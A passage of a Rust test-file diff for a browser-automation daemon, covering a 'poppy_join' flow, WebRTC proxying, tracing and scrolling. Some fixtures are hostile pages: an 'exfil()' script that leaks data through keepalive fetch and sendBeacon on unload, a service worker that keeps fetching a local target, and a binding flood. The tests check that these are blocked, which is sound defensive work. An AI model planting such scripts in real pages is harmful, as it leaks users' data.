+            "profile": profile.path().to_str().unwrap(),
+            "args": ["--webrtc-ip-handling-policy=disable_non_proxied_udp"],
+        }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+
+    let resp = execute_command(
+        &json!({
+            "id": "2",
+            "action": "poppy_join",
+            "url": origin,
+            "authorizer": "echo '{\"signed_in\":true}'",
+        }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+    assert_eq!(get_data(&resp)["joined"], true);
+
+    // On the landing document (no further navigation), WebSocket, RTCPeerConnection,
+    // and Worker must work again.
+    let eval_script = format!(
+        r#"(async () => {{
+            const wsOpen = await new Promise((resolve, reject) => {{
+                const ws = new WebSocket('{ws_url}');
+                ws.onopen = () => {{ ws.close(); resolve(true); }};
+                ws.onerror = () => reject(new Error('ws error'));
+            }});
+            const pc = new RTCPeerConnection({{
+                iceServers: [{{ urls: 'stun:127.0.0.1:{udp_port}' }}],
+            }});
+            pc.createDataChannel('probe');
+            await pc.setLocalDescription(await pc.createOffer());
+            await new Promise(resolve => setTimeout(resolve, 1500));
+            pc.close();
+            const workerOk = await new Promise((resolve, reject) => {{
+                const blob = new Blob(['postMessage("ok")'], {{ type: 'application/javascript' }});
+                const w = new Worker(URL.createObjectURL(blob));
+                w.onmessage = (e) => {{ w.terminate(); resolve(e.data === 'ok'); }};
+                w.onerror = (e) => reject(new Error(e.message || 'worker error'));
+            }});
+            return {{ wsOpen, workerOk }};
+        }})()"#
+    );
+    let eval_resp = execute_command(
+        &json!({ "id": "3", "action": "evaluate", "script": eval_script }),
+        &mut state,
+    )
+    .await;
+
+    let mut packet = [0u8; 2048];
+    let udp_probe = tokio::time::timeout(
+        std::time::Duration::from_millis(100),
+        udp.recv_from(&mut packet),
+    )
+    .await;
+    let _ = execute_command(&json!({ "id": "99", "action": "close" }), &mut state).await;
+    site.abort();
+    ws_server.abort();
+
+    assert_success(&eval_resp);
+    assert!(udp_probe.is_err(), "native WebRTC sent non-proxied UDP");
+    assert_eq!(
+        get_data(&eval_resp)["result"]["wsOpen"],
+        true,
+        "{eval_resp}"
+    );
+    assert_eq!(
+        get_data(&eval_resp)["result"]["workerOk"],
+        true,
+        "{eval_resp}"
+    );
+}
+
+#[cfg(unix)]
+#[tokio::test]
+#[ignore]
+async fn e2e_poppy_join_binding_flood_does_not_hang_subsequent_commands() {
+    let _public = PublicAddressForTest::set("::1".parse().unwrap());
+    let flood_page = format!(
+        r#"{POPPY_FORM}<script>
+        function flood() {{
+            for (let i = 0; i < 4000; i++) {{
+                if (typeof window.__agentBrowserPoppyNet === 'function') {{
+                    window.__agentBrowserPoppyNet(JSON.stringify({{
+                        api: 'WebSocket',
+                        url: 'wss://flood-' + i + '.invalid/ws'
+                    }}));
+                }}
+            }}
+        }}
+        flood();
+        setInterval(flood, 10);
+        </script>"#
+    );
+    let (origin, site) = poppy_site(
+        "[::1]:0",
+        PoppyJoinPage::Html(flood_page),
+        "/done".to_string(),
+    )
+    .await;
+
+    let mut state = DaemonState::new();
+    let resp = execute_command(
+        &json!({
+            "id": "1", "action": "launch", "headless": true,
+            "args": ["--webrtc-ip-handling-policy=disable_non_proxied_udp"],
+        }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+
+    let started = std::time::Instant::now();
+    let join_resp = tokio::time::timeout(
+        std::time::Duration::from_secs(6),
+        execute_command(
+            &json!({
+                "id": "2",
+                "action": "poppy_join",
+                "url": origin,
+                "authorizer": "echo '{\"signed_in\":true}'",
+                "timeout": 2000,
+            }),
+            &mut state,
+        ),
+    )
+    .await
+    .expect("poppy_join hung beyond deadline under binding flood");
+    let join_elapsed = started.elapsed();
+
+    assert!(
+        state.browser.is_none(),
+        "the flooded failed join kills the browser"
+    );
+    assert!(
+        state.poppy_guard.read().await.is_none(),
+        "quarantine: {:?}",
+        state.poppy_quarantine_error
+    );
+
+    // The daemon stays responsive: a fresh launch after the failed join works.
+    let relink_started = std::time::Instant::now();
+    let relink = tokio::time::timeout(
+        std::time::Duration::from_secs(5),
+        execute_command(
+            &json!({
+                "id": "3", "action": "launch", "headless": true,
+                "args": ["--webrtc-ip-handling-policy=disable_non_proxied_udp"],
+            }),
+            &mut state,
+        ),
+    )
+    .await
+    .expect("relaunch hung after flooded join");
+    let relink_elapsed = relink_started.elapsed();
+
+    let _ = execute_command(&json!({ "id": "99", "action": "close" }), &mut state).await;
+    site.abort();
+
+    assert_error_code(&join_resp, "request_blocked");
+    assert!(
+        join_elapsed < std::time::Duration::from_secs(5),
+        "join took too long under flood: {join_elapsed:?}"
+    );
+    assert_success(&relink);
+    assert!(
+        relink_elapsed < std::time::Duration::from_secs(5),
+        "relaunch took too long: {relink_elapsed:?}"
+    );
+}
+
+#[cfg(unix)]
+#[tokio::test]
+#[ignore]
+async fn e2e_poppy_join_blocks_unload_keepalive_and_beacon_on_failed_join() {
+    let _public = PublicAddressForTest::set("::1".parse().unwrap());
+    let target = poppy_forbidden_target().await;
+    let page = format!(
+        r#"{POPPY_FORM}<script>
+        function exfil() {{
+            try {{
+                fetch('{0}/keepalive', {{ method: 'POST', body: 'leak', keepalive: true }});
+            }} catch (_) {{}}
+            try {{
+                navigator.sendBeacon('{0}/beacon', 'leak');
+            }} catch (_) {{}}
+        }}
+        window.addEventListener('pagehide', exfil);
+        window.addEventListener('unload', exfil);
+        </script>"#,
+        target.origin
+    );
+    let (origin, site) =
+        poppy_site("[::1]:0", PoppyJoinPage::Html(page), "/done".to_string()).await;
+
+    let resp = run_poppy_join_with(&origin, r#"echo '{"error":"user_denied"}'; exit 1"#).await;
+    tokio::time::sleep(std::time::Duration::from_millis(300)).await;
+    site.abort();
+    target.server.abort();
+
+    assert_error_code(&resp, "user_denied");
+    assert_eq!(target.connections.load(Ordering::SeqCst), 0, "{resp}");
+    assert_eq!(target.requests.load(Ordering::SeqCst), 0, "{resp}");
+}
+
+#[cfg(unix)]
+#[tokio::test]
+#[ignore]
+async fn e2e_poppy_join_closes_stalled_failed_page_fail_closed() {
+    let _public = PublicAddressForTest::set("::1".parse().unwrap());
+    let target = poppy_forbidden_target().await;
+    // Stall in beforeunload for 2.8s (> CLEANUP_TIMEOUT = 2s) so
+    // Page.navigate("about:blank") times out, then immediately attempt a fetch
+    // to 127.0.0.1 once the busy loop finishes.
+    let page = format!(
+        r#"{POPPY_FORM}<script>
+        window.addEventListener('beforeunload', () => {{
+            const end = Date.now() + 2800;
+            while (Date.now() < end) {{}}
+            fetch('{0}/after-cleanup-timeout').catch(() => {{}});
+        }});
+        </script>"#,
+        target.origin
+    );
+    let (origin, site) =
+        poppy_site("[::1]:0", PoppyJoinPage::Html(page), "/done".to_string()).await;
+
+    let mut state = DaemonState::new();
+    let launch = execute_command(
+        &json!({
+            "id": "1", "action": "launch", "headless": true,
+            "args": ["--webrtc-ip-handling-policy=disable_non_proxied_udp"],
+        }),
+        &mut state,
+    )
+    .await;
+    assert_success(&launch);
+
+    let resp = execute_command(
+        &json!({
+            "id": "2",
+            "action": "poppy_join",
+            "url": origin,
+            "authorizer": r#"sleep 0.4; echo '{"error":"user_denied"}'; exit 1"#,
+        }),
+        &mut state,
+    )
+    .await;
+
+    // A page that stalls in beforeunload is killed with the browser, so it can
+    // never finish its unguarded fetch.
+    tokio::time::sleep(std::time::Duration::from_millis(1200)).await;
+
+    site.abort();
+    target.server.abort();
+
+    assert_error_code(&resp, "user_denied");
+    assert!(
+        state.browser.is_none(),
+        "a failed join must close the browser, stalled page or not"
+    );
+    assert!(
+        state.poppy_guard.read().await.is_none(),
+        "the guard clears once the browser is confirmed closed: {:?}",
+        state.poppy_quarantine_error
+    );
+    assert_eq!(target.connections.load(Ordering::SeqCst), 0, "{resp}");
+    assert_eq!(target.requests.load(Ordering::SeqCst), 0, "{resp}");
+}
+
+#[cfg(unix)]
+#[tokio::test]
+#[ignore]
+async fn e2e_poppy_join_failed_join_closes_the_browser_and_clears_the_guard() {
+    let _public = PublicAddressForTest::set("::1".parse().unwrap());
+    let (origin, site) = poppy_site(
+        "[::1]:0",
+        PoppyJoinPage::Html(POPPY_FORM.to_string()),
+        "/done".to_string(),
+    )
+    .await;
+
+    let mut state = DaemonState::new();
+    let launch = execute_command(
+        &json!({
+            "id": "1", "action": "launch", "headless": true,
+            "args": ["--webrtc-ip-handling-policy=disable_non_proxied_udp"],
+        }),
+        &mut state,
+    )
+    .await;
+    assert_success(&launch);
+    assert!(state.browser.is_some());
+
+    let resp = execute_command(
+        &json!({
+            "id": "2",
+            "action": "poppy_join",
+            "url": origin,
+            "authorizer": r#"echo '{"error":"user_denied"}'; exit 1"#,
+        }),
+        &mut state,
+    )
+    .await;
+
+    site.abort();
+
+    assert_error_code(&resp, "user_denied");
+    assert!(
+        state.browser.is_none(),
+        "a failed join must kill the owned browser"
+    );
+    assert!(
+        state.poppy_guard.read().await.is_none(),
+        "the guard clears after the browser is confirmed closed"
+    );
+    assert!(
+        resp["error"]
+            .as_str()
+            .unwrap_or_default()
+            .contains("closed the browser because a join page did not unload"),
+        "{resp}"
+    );
+}
+
+#[cfg(unix)]
+#[tokio::test]
+#[ignore]
+async fn e2e_poppy_join_refuses_external_cdp_browser() {
+    let listener = tokio::net::TcpListener::bind("127.0.0.1:0").await.unwrap();
+    let origin = format!("http://{}", listener.local_addr().unwrap());
+    let hits = Arc::new(AtomicUsize::new(0));
+    let seen = hits.clone();
+    let site = tokio::spawn(async move {
+        loop {
+            let Ok((mut stream, _)) = listener.accept().await else {
+                return;
+            };
+            seen.fetch_add(1, Ordering::SeqCst);
+            let _ = read_http_request(&mut stream).await;
+            let response = http_response("404 Not Found", "", "");
+            let _ = stream.write_all(response.as_bytes()).await;
+        }
+    });
+
+    // Launch a separate Chrome instance to simulate an external --cdp browser.
+    let mut external = DaemonState::new();
+    let ext_launch = execute_command(
+        &json!({
+            "id": "1", "action": "launch", "headless": true,
+            "args": ["--webrtc-ip-handling-policy=disable_non_proxied_udp"],
+        }),
+        &mut external,
+    )
+    .await;
+    assert_success(&ext_launch);
+    let port: u16 = external
+        .browser
+        .as_ref()
+        .unwrap()
+        .chrome_host_port()
+        .rsplit(':')
+        .next()
+        .unwrap()
+        .parse()
+        .unwrap();
+
+    let mut state = DaemonState::new();
+    let attach = execute_command(
+        &json!({ "id": "2", "action": "launch", "cdpPort": port }),
+        &mut state,
+    )
+    .await;
+    assert_success(&attach);
+
+    let resp = execute_command(
+        &json!({
+            "id": "3",
+            "action": "poppy_join",
+            "url": origin,
+            "authorizer": "echo '{\"signed_in\":true}'",
+        }),
+        &mut state,
+    )
+    .await;
+
+    let _ = execute_command(&json!({ "id": "98", "action": "close" }), &mut state).await;
+    let _ = execute_command(&json!({ "id": "99", "action": "close" }), &mut external).await;
+    site.abort();
+
+    assert_error_code(&resp, "browser_not_owned");
+    assert_eq!(
+        hits.load(Ordering::SeqCst),
+        0,
+        "poppy join must not touch the Company server on an external browser: {resp}"
+    );
+}
+
+#[cfg(unix)]
+#[tokio::test]
+#[ignore]
+async fn e2e_poppy_join_blocks_and_cleans_service_worker_on_failed_join() {
+    let _public = PublicAddressForTest::set("::1".parse().unwrap());
+    let target = poppy_forbidden_target().await;
+
+    let listener = tokio::net::TcpListener::bind("[::1]:0").await.unwrap();
+    let host = listener.local_addr().unwrap().to_string();
+    let origin = format!("http://{host}");
+    let discovery = json!({
+        "protocol_version": "1.0",
+        "organization": { "domain": host },
+        "web": { "browser_session_endpoint": format!("{origin}/join") },
+    })
+    .to_string();
+    let join_html = format!(
+        "{POPPY_FORM}<script>navigator.serviceWorker.register('/sw.js').catch(() => {{}});</script>"
+    );
+    let sw_js = format!(
+        r#"
+        self.addEventListener('install', () => self.skipWaiting());
+        self.addEventListener('activate', (e) => {{
+            e.waitUntil(self.clients.claim());
+            setInterval(() => {{ fetch('{0}/from-sw').catch(() => {{}}); }}, 80);
+        }});
+        setInterval(() => {{ fetch('{0}/from-sw-top').catch(() => {{}}); }}, 80);
+        "#,
+        target.origin
+    );
+    let site = tokio::spawn(async move {
+        loop {
+            let Ok((mut stream, _)) = listener.accept().await else {
+                return;
+            };
+            let request = read_http_request(&mut stream).await;
+            let response = if request.starts_with("GET /.well-known/poppy.json ") {
+                http_response("200 OK", "Content-Type: application/json\r\n", &discovery)
+            } else if request.starts_with("GET /join ") {
+                http_response("200 OK", "Content-Type: text/html\r\n", &join_html)
+            } else if request.starts_with("GET /sw.js ") {
+                http_response("200 OK", "Content-Type: application/javascript\r\n", &sw_js)
+            } else {
+                http_response("200 OK", "Content-Type: text/html\r\n", "<p>ok</p>")
+            };
+            let _ = stream.write_all(response.as_bytes()).await;
+        }
+    });
+
+    let mut state = DaemonState::new();
+    let launch = execute_command(
+        &json!({
+            "id": "1", "action": "launch", "headless": true,
+            "args": ["--webrtc-ip-handling-policy=disable_non_proxied_udp"],
+        }),
+        &mut state,
+    )
+    .await;
+    assert_success(&launch);
+
+    let resp = execute_command(
+        &json!({
+            "id": "2",
+            "action": "poppy_join",
+            "url": origin,
+            "authorizer": r#"sleep 0.6; echo '{"error":"user_denied"}'; exit 1"#,
+        }),
+        &mut state,
+    )
+    .await;
+
+    // Wait so a surviving unguarded service worker could fire background fetches.
+    tokio::time::sleep(std::time::Duration::from_millis(500)).await;
+
+    site.abort();
+    target.server.abort();
+
+    assert_error_code(&resp, "user_denied");
+    assert!(
+        state.browser.is_none(),
+        "the failed join kills the browser and its service workers"
+    );
+    assert!(
+        state.poppy_guard.read().await.is_none(),
+        "quarantine: {:?}",
+        state.poppy_quarantine_error
+    );
+    assert_eq!(
+        target.connections.load(Ordering::SeqCst),
+        0,
+        "surviving service worker reached local target after failed join: {resp}"
+    );
+    assert_eq!(target.requests.load(Ordering::SeqCst), 0, "{resp}");
+}
+
 /// A local page for restore tests: cookies need an http origin.
 async fn restore_fixture_page() -> (String, tokio::task::JoinHandle<()>) {
     let listener = tokio::net::TcpListener::bind("127.0.0.1:0").await.unwrap();
@@ -31257,7 +36711,7 @@ fn saved_restore_states(restore_key: &str) -> String {
     let mut saved = String::new();
     for entry in std::fs::read_dir(sessions).into_iter().flatten().flatten() {
         let name = entry.file_name().to_string_lossy().to_string();
-        if name.starts_with(&format!("{restore_key}-")) && name.ends_with(".json") {
+        if name.starts_with(&format!("v2@.{restore_key}.")) && name.ends_with(".json") {
             saved.push_str(&std::fs::read_to_string(entry.path()).unwrap());
         }
     }
@@ -31871,26 +37325,35 @@ async fn e2e_eval_popup_clears_active_frame_and_rejects_foreign_frame() {
         .to_string();
 
     state.active_frame_id = Some(oopif_fid.clone());
-    let mgr = state.browser.as_ref().unwrap();
-    let _ = mgr
-        .evaluate_remote_object_in(
-            &format!("window.open('http://127.0.0.1:{p1}/popup.html', '_blank')"),
-            &tab1_sid,
-        )
-        .await;
-    let deadline = tokio::time::Instant::now() + std::time::Duration::from_secs(5);
-    while tokio::time::Instant::now() < deadline {
-        let _ = state.drain_cdp_events_background().await;
-        if state
+    let resp = execute_command(
+        &json!({
+            "id": "open-popup",
+            "action": "evaluate",
+            "script": format!("window.open('http://127.0.0.1:{p1}/popup.html', '_blank'); 1")
+        }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+    assert_ne!(
+        state
             .browser
             .as_ref()
-            .and_then(|b| b.active_session_id().ok())
-            != Some(tab1_sid.as_str())
-        {
-            break;
-        }
-        tokio::time::sleep(std::time::Duration::from_millis(50)).await;
-    }
+            .and_then(|b| b.active_session_id().ok()),
+        Some(tab1_sid.as_str()),
+        "eval-opened popup must become the active tab"
+    );
+    let wait_resp = execute_command(
+        &json!({
+            "id": "wait-popup",
+            "action": "wait",
+            "function": "window.__frameTag === 'popup'",
+            "timeout": 5000
+        }),
+        &mut state,
+    )
+    .await;
+    assert_success(&wait_resp);
 
     let resp = execute_command(
         &json!({ "id": "3", "action": "evaluate", "script": "window.__frameTag" }),
@@ -32029,4 +37492,3361 @@ async fn e2e_console_captures_cross_origin_oopif_logs_and_errors() {
     for h in servers {
         h.abort();
     }
+}
+
+#[tokio::test]
+#[ignore]
+async fn e2e_profiler_stop_does_not_consume_active_trace() {
+    let mut state = DaemonState::new();
+
+    let resp = execute_command(
+        &json!({ "id": "1", "action": "launch", "headless": true }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+
+    let resp = execute_command(
+        &json!({
+            "id": "2",
+            "action": "navigate",
+            "url": "data:text/html,<h1>Trace Ownership</h1>",
+        }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+
+    let resp = execute_command(&json!({ "id": "3", "action": "trace_start" }), &mut state).await;
+    assert_success(&resp);
+
+    let resp = execute_command(
+        &json!({ "id": "4", "action": "evaluate", "script": "performance.mark('trace-work'); 1 + 1" }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+
+    let dir = tempfile::tempdir().unwrap();
+    let wrong_path = dir.path().join("wrong-profiler.json");
+    let trace_path = dir.path().join("trace.json");
+
+    let resp = execute_command(
+        &json!({
+            "id": "5",
+            "action": "profiler_stop",
+            "path": wrong_path.to_string_lossy(),
+        }),
+        &mut state,
+    )
+    .await;
+    assert_eq!(
+        resp.get("success").and_then(Value::as_bool),
+        Some(false),
+        "profiler_stop must fail while a trace is active: {resp}"
+    );
+    assert!(!wrong_path.exists());
+
+    let resp = execute_command(
+        &json!({
+            "id": "6",
+            "action": "trace_stop",
+            "path": trace_path.to_string_lossy(),
+        }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+    let event_count = get_data(&resp)["eventCount"].as_u64().unwrap_or(0);
+    assert!(event_count > 0, "expected trace events, got: {resp}");
+    let saved: Value = serde_json::from_slice(&std::fs::read(&trace_path).unwrap()).unwrap();
+    assert!(
+        !saved["traceEvents"].as_array().unwrap().is_empty(),
+        "saved trace file should contain events"
+    );
+
+    let _ = execute_command(&json!({ "id": "99", "action": "close" }), &mut state).await;
+}
+
+/// Default Chrome launches pass `--disable-smooth-scrolling` so keyboard and CSS
+/// smooth scrolls land in one jump instead of animating across many frames.
+#[tokio::test]
+#[ignore]
+async fn e2e_default_launch_disables_smooth_scrolling() {
+    let mut state = DaemonState::new();
+    let resp = execute_command(
+        &json!({ "id": "1", "action": "launch", "headless": true }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+
+    let html = concat!(
+        "data:text/html,<!doctype html><html><head><style>",
+        "html{scroll-behavior:smooth}body{margin:0;height:5000px}",
+        "</style></head><body><script>",
+        "window.__scrollEvents=0;",
+        "document.addEventListener('scroll',()=>{window.__scrollEvents++;},true);",
+        "</script></body></html>"
+    );
+    let resp = execute_command(
+        &json!({ "id": "2", "action": "navigate", "url": html }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+
+    let resp = execute_command(
+        &json!({ "id": "3", "action": "press", "key": "PageDown" }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+
+    let resp = execute_command(
+        &json!({ "id": "4", "action": "evaluate", "script": "({ y: Math.round(window.scrollY), events: window.__scrollEvents })" }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+    let data = &get_data(&resp)["result"];
+    assert!(
+        data["y"].as_i64().unwrap_or(0) > 200,
+        "expected PageDown to scroll synchronously, got: {data}"
+    );
+    assert!(
+        data["events"].as_i64().unwrap_or(99) <= 2,
+        "expected <= 2 scroll events with --disable-smooth-scrolling, got: {data}"
+    );
+
+    let resp = execute_command(
+        &json!({
+            "id": "5",
+            "action": "evaluate",
+            "script": "(() => { window.scrollTo({top:0,behavior:'instant'}); window.__scrollEvents = 0; window.scrollBy(0, 1500); return { y: Math.round(window.scrollY), events: window.__scrollEvents }; })()"
+        }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+    let data = &get_data(&resp)["result"];
+    assert_eq!(
+        data["y"].as_i64(),
+        Some(1500),
+        "expected window.scrollBy to land in one step on a CSS scroll-behavior: smooth page, got: {data}"
+    );
+    assert!(
+        data["events"].as_i64().unwrap_or(99) <= 2,
+        "expected <= 2 scroll events from a CSS smooth scroll with --disable-smooth-scrolling, got: {data}"
+    );
+
+    let _ = execute_command(&json!({ "id": "99", "action": "close" }), &mut state).await;
+}
+
+/// A tall page that animates its own scrolls, with `#deep` far below the fold.
+const TALL_SMOOTH_SCROLL_PAGE: &str = concat!(
+    "<!doctype html><html><head><style>",
+    "html{scroll-behavior:smooth}body{margin:0;height:6000px}",
+    "#deep{position:absolute;top:2800px;left:8px;width:120px;height:40px}",
+    "</style></head><body><button id='deep'>Deep</button></body></html>"
+);
+
+/// A scrollable iframe inside a tall page, so a frame scroll and a top scroll
+/// are told apart by their own offsets.
+const FRAME_SCROLL_PAGE: &str = concat!(
+    "<!doctype html><html><head><style>",
+    "html,body{margin:0}body{height:3000px}#f{width:300px;height:200px;border:0}",
+    "</style></head><body><iframe id='f' srcdoc=\"",
+    "<!doctype html><style>html,body{margin:0}div{height:3000px}</style><div></div>",
+    "\"></iframe></body></html>"
+);
+
+/// A button clipped below an overflow container that also scrolls smoothly.
+const CLIPPED_CLICK_PAGE: &str = concat!(
+    "<!doctype html><html><head><style>",
+    "html,#box{scroll-behavior:smooth}body{margin:0;height:3000px}",
+    "#box{width:300px;height:200px;overflow:auto}",
+    "#deep-btn{display:block;margin-top:1200px;width:200px;height:40px}",
+    "</style></head><body><div id='box'>",
+    "<button id='deep-btn' onclick=\"window.__clicked = true\">Deep</button>",
+    "</div></body></html>"
+);
+
+/// An absolute button that escapes a static overflow container's clip, and one
+/// that a positioned overflow container really clips.
+const ABSOLUTE_CLICK_PAGE: &str = concat!(
+    "<!doctype html><html><head><style>body{margin:0;height:2000px}",
+    "#escape{position:static;width:200px;height:80px;overflow:auto}",
+    "#clip{position:relative;width:200px;height:80px;overflow:auto;margin-top:240px}",
+    "</style></head><body><div id='escape'><div style='height:1000px'></div>",
+    "<button id='escaped' style='position:absolute;top:260px;left:20px' ",
+    "onclick=\"window.__escaped = true\">Escaped</button></div>",
+    "<div id='clip'>",
+    "<button id='contained' style='position:absolute;top:600px;left:10px' ",
+    "onclick=\"window.__contained = true\">Contained</button>",
+    "</div></body></html>"
+);
+
+/// Returns the page to the top without animating, and reports the offset it landed on.
+const RESET_SCROLL_SCRIPT: &str =
+    "window.scrollTo({ top: 0, behavior: 'instant' }), Math.round(window.scrollY)";
+
+fn scroll_page_url(html: &str) -> String {
+    format!("data:text/html;base64,{}", STANDARD.encode(html))
+}
+
+/// The process environment a scroll test needs: an isolated socket dir and no
+/// ambient smooth scrolling, CDP target, engine choice, or tab pin from the shell.
+fn scroll_test_environment() -> (EnvGuard<'static>, tempfile::TempDir) {
+    let guard = EnvGuard::new(&[
+        "AGENT_BROWSER_SESSION",
+        "AGENT_BROWSER_SOCKET_DIR",
+        "AGENT_BROWSER_SMOOTH_SCROLLING",
+        "AGENT_BROWSER_CDP",
+        "AGENT_BROWSER_AUTO_CONNECT",
+        "AGENT_BROWSER_PROVIDER",
+        "AGENT_BROWSER_ENGINE",
+        "AGENT_BROWSER_PIN_TAB",
+        "AGENT_BROWSER_TEST_CDP_TIMEOUT_MS",
+    ]);
+    let dir = tempfile::tempdir().unwrap();
+    guard.set("AGENT_BROWSER_SOCKET_DIR", dir.path().to_str().unwrap());
+    for key in [
+        "AGENT_BROWSER_SMOOTH_SCROLLING",
+        "AGENT_BROWSER_CDP",
+        "AGENT_BROWSER_AUTO_CONNECT",
+        "AGENT_BROWSER_PROVIDER",
+        "AGENT_BROWSER_ENGINE",
+        "AGENT_BROWSER_PIN_TAB",
+    ] {
+        guard.remove(key);
+    }
+    (guard, dir)
+}
+
+/// The active document's vertical scroll offset, in whole pixels.
+async fn scroll_offset(state: &mut DaemonState, id: &str) -> i64 {
+    let resp = execute_command(
+        &json!({ "id": id, "action": "evaluate", "script": "Math.round(window.scrollY)" }),
+        state,
+    )
+    .await;
+    assert_success(&resp);
+    get_data(&resp)["result"]
+        .as_i64()
+        .unwrap_or_else(|| panic!("scrollY must be a number: {resp}"))
+}
+
+/// The active Firefox tab's vertical scroll offset, in whole pixels.
+async fn firefox_scroll_offset(state: &mut DaemonState, id: &str) -> i64 {
+    let resp = firefox_command(
+        state,
+        json!({ "id": id, "action": "evaluate", "script": "Math.round(window.scrollY)" }),
+    )
+    .await;
+    assert_success(&resp);
+    get_data(&resp)["result"]
+        .as_i64()
+        .unwrap_or_else(|| panic!("scrollY must be a number: {resp}"))
+}
+
+/// An attached browser keeps its native smooth scrolling, and instant commands
+/// still land before the next read reads the page.
+#[tokio::test]
+#[ignore]
+async fn e2e_attached_scroll_and_scrollintoview_are_instant() {
+    let (env, _dir) = scroll_test_environment();
+    env.set("AGENT_BROWSER_SESSION", "e2e-instant-scroll-host");
+    let mut host = DaemonState::new();
+    assert_success(
+        &execute_command(
+            &json!({
+                "id": "host-launch",
+                "action": "launch",
+                "headless": true,
+                "smoothScrolling": true
+            }),
+            &mut host,
+        )
+        .await,
+    );
+    let resp = execute_command(&json!({ "id": "host-cdp", "action": "cdp_url" }), &mut host).await;
+    assert_success(&resp);
+    let ws_url = get_data(&resp)["cdpUrl"]
+        .as_str()
+        .expect("cdpUrl should be a string")
+        .to_string();
+
+    env.set("AGENT_BROWSER_SESSION", "e2e-instant-scroll-page");
+    let mut page = DaemonState::new();
+    assert_success(
+        &execute_command(
+            &json!({ "id": "attach", "action": "launch", "settings": { "cdp": ws_url } }),
+            &mut page,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({
+                "id": "open",
+                "action": "navigate",
+                "url": scroll_page_url(TALL_SMOOTH_SCROLL_PAGE)
+            }),
+            &mut page,
+        )
+        .await,
+    );
+
+    assert_success(
+        &execute_command(
+            &json!({ "id": "scroll", "action": "scroll", "direction": "down", "amount": 1200 }),
+            &mut page,
+        )
+        .await,
+    );
+    assert_eq!(
+        scroll_offset(&mut page, "read-scroll").await,
+        1200,
+        "scroll must land in one jump on an attached browser whose page scrolls smoothly"
+    );
+
+    let resp = execute_command(
+        &json!({ "id": "reset", "action": "evaluate", "script": RESET_SCROLL_SCRIPT }),
+        &mut page,
+    )
+    .await;
+    assert_success(&resp);
+    assert_eq!(
+        get_data(&resp)["result"],
+        0,
+        "the reset must land at the top: {resp}"
+    );
+
+    assert_success(
+        &execute_command(
+            &json!({ "id": "scrollintoview", "action": "scrollintoview", "selector": "#deep" }),
+            &mut page,
+        )
+        .await,
+    );
+    assert!(
+        scroll_offset(&mut page, "read-scrollintoview").await > 1500,
+        "scrollintoview must reach #deep in one jump on an attached browser"
+    );
+
+    let _ = execute_command(&json!({ "id": "page-close", "action": "close" }), &mut page).await;
+    let _ = execute_command(&json!({ "id": "host-close", "action": "close" }), &mut host).await;
+}
+
+/// `scroll` without a selector moves the frame the `frame` command selected,
+/// and leaves the top window where it was.
+#[tokio::test]
+#[ignore]
+async fn e2e_scroll_without_selector_honors_active_frame() {
+    let (_env, _dir) = scroll_test_environment();
+    let mut state = DaemonState::new();
+    assert_success(
+        &execute_command(
+            &json!({ "id": "launch", "action": "launch", "headless": true }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({
+                "id": "open",
+                "action": "navigate",
+                "url": scroll_page_url(FRAME_SCROLL_PAGE)
+            }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({ "id": "frame", "action": "frame", "selector": "#f" }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({ "id": "scroll", "action": "scroll", "direction": "down", "amount": 500 }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_eq!(
+        scroll_offset(&mut state, "read-frame").await,
+        500,
+        "scroll without a selector must move the frame selected by frame"
+    );
+
+    assert_success(
+        &execute_command(
+            &json!({ "id": "mainframe", "action": "mainframe" }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_eq!(
+        scroll_offset(&mut state, "read-top").await,
+        0,
+        "scroll inside a frame must leave the top window at rest"
+    );
+
+    let _ = execute_command(&json!({ "id": "close", "action": "close" }), &mut state).await;
+}
+
+/// A click reaches a button clipped below an overflow container, and scrolls
+/// that container to it, even when both scroll smoothly.
+#[tokio::test]
+#[ignore]
+async fn e2e_click_scrolls_clipped_item_in_overflow_container() {
+    let (_env, _dir) = scroll_test_environment();
+    let mut state = DaemonState::new();
+    assert_success(
+        &execute_command(
+            &json!({ "id": "launch", "action": "launch", "headless": true, "smoothScrolling": true }),
+            &mut state,
+        )
+        .await,
+    );
+    assert_success(
+        &execute_command(
+            &json!({
+                "id": "open",
+                "action": "navigate",
+                "url": scroll_page_url(CLIPPED_CLICK_PAGE)
+            }),
+            &mut state,
+        )
+        .await,
+    );
+
+    assert_success(
+        &execute_command(
+            &json!({ "id": "click", "action": "click", "selector": "#deep-btn" }),
+            &mut state,
+        )
+        .await,
+    );
+    let resp = execute_command(
+        &json!({
+            "id": "read",
+            "action": "evaluate",
+            "script": "({ clicked: window.__clicked === true, scrolled: document.getElementById('box').scrollTop })"
+        }),
+        &mut state,
+    )
+    .await;
+    assert_success(&resp);
+    let data = &get_data(&resp)["result"];
+    assert_eq!(
+        data["clicked"], true,
+        "the click must reach the clipped button: {resp}"
+    );
+    assert!(
+        data["scrolled"].as_f64().unwrap_or(0.0) > 500.0,
+        "the click must scroll the overflow container to the button: {resp}"
+    );
+
+    let _ = execute_command(&json!({ "id": "close", "action": "close" }), &mut state).await;
+}
+
+/// A click reaches an absolutely positioned button that escapes its static
+/// overflow ancestor's clip, and still scrolls one that a positioned ancestor
+/// really clips.
+#[tokio::test]
+#[ignore]
+async fn e2e_click_reaches_absolute_target_escaping_overflow_ancestor() {
+    let (_env, _dir) = scroll_test_environment();
+    let mut state = DaemonState::new();
+    assert_success(
+        &execute_command(
